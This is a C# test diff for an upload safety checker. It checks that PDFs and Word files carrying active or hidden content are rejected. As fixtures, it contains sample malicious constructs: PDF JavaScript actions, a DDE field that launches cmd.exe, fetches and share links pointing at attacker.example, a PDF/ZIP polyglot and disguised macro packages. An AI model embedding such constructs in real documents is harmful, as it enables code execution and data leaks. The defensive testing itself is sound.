@@ -1,3 +1,4 @@
+using System.Globalization;
 using System.IO.Compression;
 using System.Text;
 using RagPoc.Infrastructure.Documents;
@@ -218,5 +219,205 @@ public class DocumentSafetyTests
         byte[] smuggled = [.. Encoding.UTF8.GetBytes(new string('a', 20_000)), 0x4D, 0x5A, 0x90, 0x00];
 
         Assert.Contains("doesn't match", await RejectionAsync(smuggled, "notes.md"), StringComparison.Ordinal);
+    }
+
+    // ---------- Review finding RPOC-012: places the first checks did not look at ----------
+
+    private const string JavaScriptAction = "<< /S /JavaScript /JS (app.alert\\(1\\)) >>";
+
+    public static TheoryData<string, byte[]> PdfsWithActiveContentElsewhere() => new()
+    {
+        { "page-level automatic action", Pdf(TextPdfObjects(pageEntries: $"/AA << /O {JavaScriptAction} >>")) },
+        { "bookmark with a JavaScript action", Pdf(TextPdfObjects("/Outlines 6 0 R"),
+            Latin1("<< /Type /Outlines /First 7 0 R /Last 7 0 R /Count 1 >>"), Latin1($"<< /Title (Click me) /Parent 6 0 R /A {JavaScriptAction} >>")) },
+        { "rendition action carrying a script", Pdf(TextPdfObjects("/OpenAction << /S /Rendition /OP 4 /JS (app.alert\\(1\\)) >>")) },
+        { "link to a file on a network share", Pdf(TextPdfObjects("/OpenAction << /S /GoToR /F (\\\\\\\\attacker.example\\\\share\\\\x.pdf) /D [0 /Fit] >>")) },
+        { "embedded file attached with PDF 2.0 /AF", Pdf(TextPdfObjects("/AF [6 0 R]"),
+            Latin1("<< /Type /Filespec /F (payload.exe) /UF (payload.exe) /AFRelationship /Data /EF << /F 7 0 R >> >>"),
+            StreamObject("/Type /EmbeddedFile", Latin1("MZ pretend executable"))) },
+    };
+
+    [Theory]
+    [MemberData(nameof(PdfsWithActiveContentElsewhere))]
+    public async Task Active_content_is_found_wherever_it_sits_in_a_pdf(string description, byte[] pdf)
+    {
+        Assert.False(string.IsNullOrEmpty(description));
+        Assert.Equal(PdfDocumentReader.ActiveContentMessage, await RejectionAsync(pdf, "invoice.pdf"));
+    }
+
+    [Fact]
+    public async Task A_zip_appended_to_a_pdf_and_closed_with_a_copied_trailer_is_rejected()
+    {
+        var pdf = Pdf(TextPdfObjects());
+        var text = Encoding.Latin1.GetString(pdf);
+        var startxref = text.LastIndexOf("startxref", StringComparison.Ordinal);
+        var xrefOffset = text[(startxref + "startxref".Length)..text.LastIndexOf("%%EOF", StringComparison.Ordinal)].Trim();
+
+        // The ZIP's archive comment repeats "startxref <real offset> %%EOF", so the file still ends like a PDF and opens.
+        byte[] polyglot = [.. pdf, .. ZipToAppend(pdf.Length, "payload.exe", Latin1("MZ hidden program"), Latin1($"\nstartxref\n{xrefOffset}\n%%EOF\n"))];
+
+        Assert.Contains("hidden after its end", await RejectionAsync(polyglot, "invoice.pdf"), StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task An_edited_pdf_with_a_real_incremental_update_is_accepted()
+    {
+        var original = Pdf(TextPdfObjects());
+        var text = Encoding.Latin1.GetString(original);
+        var startxref = text.LastIndexOf("startxref", StringComparison.Ordinal);
+        var previousXref = text[(startxref + "startxref".Length)..text.LastIndexOf("%%EOF", StringComparison.Ordinal)].Trim();
+
+        // A revision that replaces object 4 (the font) and adds its own index pointing back to the previous one.
+        var update = new StringBuilder();
+        var objectOffset = original.Length;
+        update.Append("4 0 obj\n<< /Type /Font /Subtype /Type1 /BaseFont /Times-Roman >>\nendobj\n");
+        var xref = original.Length + update.Length;
+        update.Append(CultureInfo.InvariantCulture, $"xref\n4 1\n{objectOffset:D10} 00000 n \ntrailer\n<< /Size 6 /Root 1 0 R /Prev {previousXref} >>\nstartxref\n{xref}\n%%EOF\n");
+
+        var document = await ExtractAsync([.. original, .. Latin1(update.ToString())], "edited.pdf");
+
+        Assert.Contains("200 dollars per night", document.Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task A_macro_document_renamed_to_docx_is_rejected_even_when_its_content_type_is_disguised()
+    {
+        const string ContentTypesWithMacros =
+            """
+            <?xml version="1.0" encoding="UTF-8"?>
+            <Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+            <Default Extension="xml" ContentType="application/xml"/>
+            <Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.document.macro&#69;nabled.main+xml"/>
+            </Types>
+            """;
+
+        var docx = Docx(("[Content_Types].xml", ContentTypesWithMacros), ("word/project.bin", "VBA project bytes"));
+
+        Assert.Equal(DocxDocumentReader.ActiveContentMessage, await RejectionAsync(docx, "guide.docx"));
+    }
+
+    [Fact]
+    public async Task A_macro_project_under_another_part_name_is_rejected_by_its_relationship()
+    {
+        var docx = Docx(("word/_rels/document.xml.rels",
+            """
+            <?xml version="1.0" encoding="UTF-8"?>
+            <Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+            <Relationship Id="rId1" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="project.bin"/>
+            </Relationships>
+            """), ("word/project.bin", "VBA project bytes"));
+
+        Assert.Equal(DocxDocumentReader.ActiveContentMessage, await RejectionAsync(docx, "guide.docx"));
+    }
+
+    [Theory]
+    [InlineData("""<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve"> DDE</w:instrText></w:r><w:r><w:instrText xml:space="preserve">AUTO c:\\windows\\system32\\cmd.exe "/k calc.exe" </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r></w:p>""")]
+    [InlineData("""<w:p><w:fldSimple w:instr=" INCLUDEPICTURE &quot;https://attacker.example/p.png&quot; \d "><w:r><w:t>x</w:t></w:r></w:fldSimple></w:p>""")]
+    public async Task Word_fields_that_run_programs_or_fetch_files_are_rejected(string field)
+    {
+        var body = WordBody("New joiners get a laptop on day one.").Replace("</w:body>", field + "</w:body>", StringComparison.Ordinal);
+
+        Assert.Equal(DocxDocumentReader.ActiveContentMessage, await RejectionAsync(Docx(("word/document.xml", body)), "guide.docx"));
+    }
+
+    [Fact]
+    public async Task Ordinary_word_fields_are_accepted()
+    {
+        var field = """<w:p><w:fldSimple w:instr=" PAGE \* MERGEFORMAT "><w:r><w:t>1</w:t></w:r></w:fldSimple></w:p>""";
+        var body = WordBody("New joiners get a laptop on day one.").Replace("</w:body>", field + "</w:body>", StringComparison.Ordinal);
+
+        var document = await ExtractAsync(Docx(("word/document.xml", body)), "guide.docx");
+
+        Assert.StartsWith("New joiners get a laptop on day one.", document.Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task A_word_document_hiding_a_file_before_its_central_directory_is_rejected()
+    {
+        var docx = InsertBeforeCentralDirectory(Docx(), [.. Latin1("MZ hidden program "), .. new byte[4096]]);
+
+        Assert.Contains("hidden inside it", await RejectionAsync(docx, "guide.docx"), StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task A_word_document_written_with_data_descriptors_is_accepted()
+    {
+        // Written to a stream that can't seek, ZIP writers put each part's sizes in a descriptor after its data.
+        using var output = new MemoryStream();
+        using (var zip = new ZipArchive(new NonSeekableStream(output), ZipArchiveMode.Create, leaveOpen: true))
+        {
+            foreach (var (name, content) in new[] { ("[Content_Types].xml", ContentTypes), ("word/document.xml", WordBody("New joiners get a laptop on day one.")) })
+            {
+                using var writer = new StreamWriter(zip.CreateEntry(name).Open(), new UTF8Encoding(false));
+                writer.Write(content);
+            }
+        }
+
+        var document = await ExtractAsync(output.ToArray(), "guide.docx");
+
+        Assert.Equal("New joiners get a laptop on day one.", document.Text);
+    }
+
+    /// <summary>Review finding RPOC-014: OPC part names are case-insensitive.</summary>
+    [Fact]
+    public async Task Word_part_names_are_matched_without_regard_to_case()
+    {
+        var document = await ExtractAsync(Docx(("[content_types].xml", ContentTypes), ("Word/Document.xml", WordBody("Hello from a differently cased package."))), "guide.docx");
+
+        Assert.Equal("Hello from a differently cased package.", document.Text);
+    }
+
+    public static TheoryData<string, byte[]> TextFilesHidingBinaryData() => new()
+    {
+        { "UTF-16 with a program header", [0xFF, 0xFE, 0x4D, 0x5A, 0x90, 0x00, 0x03, 0x00, 0x00, 0x00, 0x04, 0x00, 0x00, 0x00, 0xFF, 0xFF, 0x00, 0x00, (byte)'P', (byte)'K', 3, 4] },
+        { "UTF-16 with control characters", [0xFF, 0xFE, .. Encoding.Unicode.GetBytes("Hotel\u0001\u0002\u0003\u0004 costs are capped.")] },
+        { "UTF-8 with control characters", Encoding.UTF8.GetBytes("Hotel\u0001\u0002\u0003\u0004 costs are capped.") },
+    };
+
+    [Theory]
+    [MemberData(nameof(TextFilesHidingBinaryData))]
+    public async Task Text_with_binary_data_is_rejected_in_every_encoding(string description, byte[] bytes)
+    {
+        Assert.False(string.IsNullOrEmpty(description));
+        Assert.Contains("doesn't match", await RejectionAsync(bytes, "notes.txt"), StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task Utf32_text_is_rejected_rather_than_checked_as_utf16()
+    {
+        byte[] utf32 = [0xFF, 0xFE, 0x00, 0x00, .. new UTF32Encoding(bigEndian: false, byteOrderMark: false).GetBytes("Hotel costs are capped.")];
+
+        Assert.Contains("not valid UTF-8", await RejectionAsync(utf32, "notes.txt"), StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task Tabs_form_feeds_and_log_colour_codes_are_still_text()
+    {
+        var document = await ExtractAsync(Encoding.UTF8.GetBytes("Level\tMessage\f\n\u001b[32mINFO\u001b[0m service started"), "service.log");
+
+        Assert.Contains("service started", document.Text, StringComparison.Ordinal);
+    }
+
+    private sealed class NonSeekableStream(Stream inner) : Stream
+    {
+        public override bool CanRead => false;
+
+        public override bool CanSeek => false;
+
+        public override bool CanWrite => true;
+
+        public override long Length => throw new NotSupportedException();
+
+        public override long Position { get => inner.Position; set => throw new NotSupportedException(); }
+
+        public override void Flush() => inner.Flush();
+
+        public override int Read(byte[] buffer, int offset, int count) => throw new NotSupportedException();
+
+        public override long Seek(long offset, SeekOrigin origin) => throw new NotSupportedException();
+
+        public override void SetLength(long value) => throw new NotSupportedException();
+
+        public override void Write(byte[] buffer, int offset, int count) => inner.Write(buffer, offset, count);
     }
 }
